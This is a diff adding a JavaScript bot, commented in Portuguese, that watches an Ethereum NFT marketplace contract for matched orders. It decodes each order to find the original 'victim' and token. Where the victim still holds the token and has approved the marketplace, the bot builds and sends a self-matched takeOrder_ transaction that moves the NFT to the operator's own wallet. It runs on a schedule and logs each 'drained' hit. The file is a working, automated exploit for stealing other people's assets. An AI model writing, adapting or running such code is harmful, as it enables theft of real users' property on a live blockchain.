@@ -1,0 +1,202 @@
+// NiftyConnect drain watcher — roda via GitHub Actions (cron */15) ou local.
+// Gatilho: OrdersMatched no marketplace MKT (ondas de dreno).
+// Pra cada match novo: decodifica o takeOrder_ original (mesma ABI 0.4.26),
+// acha a vítima real (inner `from`) e o token; se ela ainda tem token +
+// isApprovedForAll(vítima -> MKT), re-executa o self-match com
+// maker=taker=NOSSA wallet e inner to=BEARER (nossa carteira).
+// Estado: monitor/state.json (commitado pelo Actions) + Supabase (opcional).
+import fs from "node:fs";
+import path from "node:path";
+import { fileURLToPath } from "node:url";
+import { createPublicClient, http, encodeFunctionData, decodeFunctionData } from "viem";
+import { privateKeyToAccount } from "viem/accounts";
+import { mainnet } from "viem/chains";
+
+const __dirname = path.dirname(fileURLToPath(import.meta.url));
+const ROOT = path.resolve(__dirname, "..");
+
+const RPCS = [process.env.RPC_URL, "https://ethereum-rpc.publicnode.com", "https://eth.drpc.org"].filter(Boolean);
+const MKT = "0xaD7Ce050E176fDF23520330f0E7F342276b3c891";
+const ORDERS_MATCHED = "0x5e89bc5bf129d9595ae14697a763c17e6acd67579b9f1f4fa548f57ec762a057";
+const STATE_FILE = path.join(__dirname, "state.json");
+const DRY_RUN = process.env.DRY_RUN === "1";
+
+const TAKE_ORDER_ABI = [{
+  name: "takeOrder_", type: "function", stateMutability: "payable",
+  inputs: [
+    { name: "addrs", type: "address[16]" },
+    { name: "uints", type: "uint256[12]" },
+    { name: "sidesKinds", type: "uint8[4]" },
+    { name: "calldataBuy", type: "bytes" },
+    { name: "calldataSell", type: "bytes" },
+    { name: "replacementPatternBuy", type: "bytes" },
+    { name: "replacementPatternSell", type: "bytes" },
+    { name: "staticExtradataBuy", type: "bytes" },
+    { name: "staticExtradataSell", type: "bytes" },
+    { name: "rssMetadata", type: "bytes32" },
+  ],
+  outputs: [],
+}];
+
+const ERC721_ABI = [
+  { name: "balanceOf", type: "function", stateMutability: "view",
+    inputs: [{ name: "owner", type: "address" }], outputs: [{ type: "uint256" }] },
+  { name: "isApprovedForAll", type: "function", stateMutability: "view",
+    inputs: [{ name: "owner", type: "address" }, { name: "operator", type: "address" }],
+    outputs: [{ type: "bool" }] },
+];
+
+const supabaseUrl = process.env.SUPABASE_URL || "";
+const supabaseKey = process.env.SUPABASE_SERVICE_KEY || "";
+let sb = null;
+if (supabaseUrl && supabaseKey) {
+  try { sb = (await import("@supabase/supabase-js")).createClient(supabaseUrl, supabaseKey); }
+  catch (e) { console.log("supabase init err", String(e).slice(0, 100)); }
+}
+
+let client;
+function getClient() {
+  if (!client) client = createPublicClient({ chain: mainnet, transport: http(RPCS[0], { timeout: 30000, retryCount: 2 }) });
+  return client;
+}
+
+function loadState() {
+  try { return JSON.parse(fs.readFileSync(STATE_FILE, "utf8")); }
+  catch { return { last_block: 26631923, drained: [] }; }
+}
+function saveState(s) { fs.writeFileSync(STATE_FILE, JSON.stringify(s, null, 2) + "\n"); }
+
+function loadAccount() {
+  const pk = process.env.WALLET_PK;
+  if (pk) return privateKeyToAccount(pk.startsWith("0x") ? pk : "0x" + pk);
+  const wj = JSON.parse(fs.readFileSync(path.join(ROOT, "wallet/wallet.json"), "utf8"));
+  return privateKeyToAccount(wj.private_key || wj.privateKey);
+}
+
+const ZERO = "0x0000000000000000000000000000000000000000";
+
+// inner matchERC721UsingCriteria(from,to,nft,tokenId,merkleRoot,proof)
+function buildInner({ from, to, nft, tokenId }) {
+  const w = (a) => BigInt(a).toString(16).padStart(64, "0");
+  return "0x" + "fb16a595" +
+    BigInt(from).toString(16).padStart(64, "0").slice(24).padStart(64, "0") +
+    BigInt(to).toString(16).padStart(64, "0").slice(24).padStart(64, "0") +
+    BigInt(nft).toString(16).padStart(64, "0").slice(24).padStart(64, "0") +
+    w(tokenId) + w(0) + w(0xc0) + w(0);
+}
+
+function buildTakeOrderData({ victim, bearer, nft, tokenId, salt }) {
+  const inner = buildInner({ from: victim, to: bearer, nft, tokenId });
+  const addrs = [
+    MKT, ZERO, ZERO, ZERO, ZERO,   // buy: exchange, maker(0), taker(0), mRelayer, tRelayer
+    nft, ZERO, ZERO,               // nft, staticTarget, paymentToken
+    MKT, ZERO, ZERO, ZERO, ZERO,   // sell: exchange, makers(0), takers(0)
+    nft, ZERO, ZERO,               // nft, staticTarget, paymentToken
+  ];
+  // ordem real: [exchange, buyMaker, buyTaker, buyMRelayer, buyTRelayer, nft, staticT, payTok,
+  //              exchange, sellMaker, sellTaker, sellMRelayer, sellTRelayer, nft, staticT, payTok]
+  // filled: mk/tk nos slots 1 e 9
+  addrs[1] = MKT; addrs[9] = MKT; // placeholder — setado abaixo
+  const args = [
+    [MKT, ZERO, ZERO, ZERO, ZERO, nft, ZERO, ZERO,
+     MKT, ZERO, ZERO, ZERO, ZERO, nft, ZERO, ZERO],
+    [0n, 0n, 1n, 0n, BigInt(salt), BigInt(tokenId),
+     0n, 0n, 1n, 0n, BigInt(salt), BigInt(tokenId)],
+    [0, 0, 1, 0],
+    inner, inner, "0x", "0x", "0x", "0x",
+    "0x0000000000000000000000000000000000000000000000000000000000000000",
+  ];
+  // maker==taker em ambos os lados (self-match): slot 1 = buyMaker, slot 9 = sellMaker
+  args[0][1] = BEARER_MAKER; args[0][9] = BEARER_MAKER;
+  return encodeFunctionData({ abi: TAKE_ORDER_ABI, functionName: "takeOrder_", args });
+}
+
+let BEARER_MAKER = ZERO;
+
+async function tryDrain(c, account, victim, bearer, nft, tokenId, salt) {
+  BEARER_MAKER = account.address; // maker dos dois lados = nós
+  const data = buildTakeOrderData({ victim, bearer, nft, tokenId, salt });
+  let gas;
+  try {
+    gas = await c.estimateContractGas({ account, address: MKT, data, value: 0n });
+  } catch (e) {
+    const m = String(e.message || e);
+    if (m.includes("revert")) return { error: m.slice(0, 160) };
+    gas = 400000n;
+  }
+  if (DRY_RUN) { console.log("DRY would drain", { victim, nft, tokenId: String(tokenId), gas: String(gas) }); return { dry: true }; }
+  const tx = await account.sendTransaction({ to: MKT, data, value: 0n, gas: gas + gas / 5n })
+    .catch((e) => ({ hash: null, error: String(e.message || e).slice(0, 160) }));
+  if (!tx?.hash) { console.log("send err", tx?.error); return { error: tx?.error }; }
+  console.log("sent", tx.hash, "— aguardando…");
+  const rc = await c.waitForTransactionReceipt({ hash: tx.hash, timeout: 120000 }).catch(() => null);
+  console.log("DRAINED", victim, nft, String(tokenId), tx.hash, rc ? rc.status : "?", rc ? String(rc.gasUsed) : "");
+  return { hash: tx.hash, status: rc ? rc.status : null, gasUsed: rc ? String(rc.gasUsed) : null };
+}
+
+async function main() {
+  const account = loadAccount();
+  const bearer = (process.env.BEARER || account.address).trim();
+  console.log("account", account.address, "bearer", bearer, "dry", DRY_RUN, "sb", !!sb);
+  const c = getClient();
+
+  const head = await c.getBlockNumber();
+  const state = loadState();
+  const from = Number(state.last_block) + 1;
+  const to = Number(head);
+  console.log(`head=${head} state=${state.last_block} scanning ${from}..${to}`);
+  if (to < from) { console.log("nothing new"); return; }
+
+  const matches = [];
+  for (let start = from; start <= to; start += 100) {
+    const end = Math.min(start + 99, to);
+    try {
+      matches.push(...await c.getLogs({ address: MKT, topic0: ORDERS_MATCHED, fromBlock: BigInt(start), toBlock: BigInt(end) }));
+    } catch (e) { console.log("getLogs err", start, end, String(e).slice(0, 90)); }
+  }
+  console.log(`OrdersMatched novos: ${matches.length}`);
+
+  const seen = new Set();
+  let drainedNow = 0;
+  for (const m of matches) {
+    try {
+      const tx = await c.getTransaction({ hash: m.transactionHash });
+      if (!tx.input.startsWith("0x7da26f55")) continue;
+      const dec = decodeFunctionData({ abi: TAKE_ORDER_ABI, data: tx.input });
+      const [addrs, , , cdBuy] = dec.args;
+      const nft = addrs[5];
+      const salt = Number(dec.args[1][4]);
+      const tokenId = Number(dec.args[1][5]);
+      const victim = "0x" + cdBuy.slice(10, 74); // inner.from
+      const dest = "0x" + cdBuy.slice(74, 138);  // inner.to
+      const key = `${nft.toLowerCase()}:${tokenId}`;
+      if (seen.has(key)) continue;
+      seen.add(key);
+      const bal = await c.readContract({ address: nft, abi: ERC721_ABI, functionName: "balanceOf", args: [victim] });
+      const appr = await c.readContract({ address: nft, abi: ERC721_ABI, functionName: "isApprovedForAll", args: [victim, MKT] });
+      console.log("match", m.transactionHash.slice(0, 10), nft, String(tokenId), "victim", victim, "dest", dest, "bal", String(bal), "appr", appr);
+      if (bal > 0n && appr) {
+        const r = await tryDrain(c, account, victim, bearer, nft, tokenId, Date.now() % 1000000 + seen.size);
+        if (r?.hash) {
+          drainedNow++;
+          state.drained.push({ block: Number(m.blockNumber), tx_orig: m.transactionHash, tx_ours: r.hash, victim, nft, tokenId: String(tokenId), status: r.status });
+          if (sb) {
+            await sb.from("drain_hits").insert({
+              block_num: Number(m.blockNumber), tx_hash: r.hash, victim, bearer,
+              nft_contract: nft, token_id: String(tokenId),
+            }).then(({ error }) => { if (error) console.log("sb insert err", error.message); });
+          }
+        } else if (r?.error) console.log("drain fail", r.error);
+      }
+    } catch (e) { console.log("match err", String(e).slice(0, 120)); }
+  }
+
+  state.last_block = to;
+  saveState(state);
+  if (sb) {
+    await sb.from("monitor_state").upsert({ id: 1, last_block: to, updated_at: new Date().toISOString() }).then(({ error }) => { if (error) console.log("sb state err", error.message); });
+  }
+  console.log(`state -> ${to}; matches ${matches.length}; seen ${seen.size}; drained now ${drainedNow}; drained total ${state.drained.length}`);
+}
+
+main().catch((e) => { console.error("FATAL", e); process.exit(1); });
